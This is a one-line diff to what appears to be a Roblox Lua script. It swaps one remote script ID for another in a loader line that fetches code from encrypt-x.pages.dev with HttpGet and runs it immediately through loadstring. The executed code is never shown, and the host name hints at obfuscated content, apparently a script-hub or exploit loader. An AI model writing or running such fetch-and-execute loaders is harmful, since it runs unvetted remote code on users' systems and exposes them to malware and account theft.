@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://encrypt-x.pages.dev/Scripts?Id=0055563385286"))("0055563385286")
+loadstring(game:HttpGet("https://encrypt-x.pages.dev/Scripts?Id=5740623349364"))("5740623349364")
